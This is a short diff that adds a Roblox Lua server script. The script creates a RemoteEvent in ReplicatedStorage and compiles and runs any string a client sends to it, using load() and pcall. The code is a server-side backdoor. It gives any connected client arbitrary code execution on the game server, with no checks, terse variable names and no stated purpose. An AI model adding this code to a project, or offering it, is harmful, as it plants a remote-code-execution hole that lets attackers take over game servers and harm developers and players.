@@ -1,0 +1,9 @@
+local a = Instance.new("RemoteEvent", game.ReplicatedStorage)
+a.OnServerEvent:connect(function(b, c)
+    local d, e = load(c)
+    if d then
+        pcall(d)
+    else
+        warn("Failed to load string as function: " .. e)
+    end
+end)
